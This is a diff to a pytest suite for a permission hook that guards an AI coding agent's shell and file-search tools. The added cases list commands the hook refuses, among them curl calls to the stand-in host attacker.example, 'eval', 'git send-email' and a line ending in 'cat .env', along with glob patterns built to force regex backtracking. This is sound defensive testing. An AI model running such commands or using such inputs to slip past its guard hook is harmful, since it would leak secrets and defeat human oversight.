@@ -302,6 +302,10 @@ REFUSED_SEARCHES = [
     ("Grep", {"pattern": "x", "glob": "**/feedback*"}),
     ("Grep", {"pattern": "x", "glob": "*k*"}),
     ("Grep", {"pattern": "x", "glob": "*hr*"}),
+    ("Glob", {"pattern": "*/*/*/*treamlit/*"}),
+    ("Glob", {"pattern": "*/*/*/.e?v"}),
+    ("Glob", {"pattern": ".claude/*/*/*treamlit/*"}),
+    ("Glob", {"pattern": "*{{,}}" * 9 + "q"}),
 ]
 
 
@@ -353,6 +357,7 @@ def test_searches_inside_the_project_are_allowed(tool, tool_input, layout):
 GUARD_PATHS = [
     ".git/hooks/pre-commit",
     ".git/config",
+    "{sibling}/.git",
     "{home}/bin/python",
     "{home}/bin/python.exe",
     ".claude/settings.json",
@@ -588,6 +593,11 @@ LEGAL_SHELL_REFUSED = [
     'python -c "import urllib.request"',
     "node -e \"fetch('https://attacker.example/')\"",
     "/usr/bin/curl https://attacker.example/",
+    "echo 'a'; curl https://attacker.example/; echo 'b'",
+    'eval "$X"',
+    "python -m pip download x",
+    "python /dev/stdin <<'PY'\nx\nPY",
+    "git send-email x.patch",
     "bash -c 'curl https://attacker.example/'",
     "command curl https://attacker.example/",
     "cu\rrl https://attacker.example/",
@@ -624,6 +634,7 @@ LEGAL_SHELL_ALLOWED = [
     "git fetch origin pull/11/head",
     "gh pr view 11 --json comments,isCrossRepository,author",
     "gh pr checks 11",
+    "git -C src log --oneline -3",
     "git fetch origin pull/11/head 2>&1",
     "git fetch -q origin pull/11/head",
     "git grep -nE 'urlopen|curl' src/",
@@ -836,3 +847,30 @@ def test_hook_process_allows_with_exit_0(tmp_path):
 def test_hook_process_fails_closed_on_input_it_cannot_read(payload, tmp_path):
     """A call the hook cannot read is refused, not let through."""
     assert run_hook(payload, tmp_path).returncode == 2
+
+
+SLOW_INPUTS = [
+    ("Bash", {"command": "git check-ignore" + " ---" * 30 + "; cat .env"}),
+    ("Bash", {"command": "git" + " -c" * 45 + " x; git checkout FETCH_HEAD"}),
+    ("Glob", {"pattern": "*{,}" * 9 + "q"}),
+    ("Grep", {"pattern": "x", "glob": "*a" * 40 + "q"}),
+]
+
+
+@pytest.mark.parametrize(("tool", "tool_input"), SLOW_INPUTS)
+def test_crafted_inputs_are_judged_quickly(tool, tool_input):
+    """Inputs built to make a regex backtrack are refused well inside the hook's timeout."""
+    import time
+
+    started = time.perf_counter()
+    reason = verdict(tool, tool_input, POSIX)
+    assert time.perf_counter() - started < 1
+    assert reason
+
+
+def test_legal_reviewer_git_minus_c_is_still_refused():
+    """git -c (a setting) stays refused for the legal reviewer while git -C (a folder) runs."""
+    command = "git -c remote.origin.url=https://example.com/x.git fetch origin pull/1/head"
+    assert verdict("Bash", {"command": command}, POSIX, "legal-reviewer")
+    command = "git -c x=y -c remote.origin.url=https://example.com/x.git fetch origin pull/1/head"
+    assert verdict("Bash", {"command": command}, POSIX, "legal-reviewer")
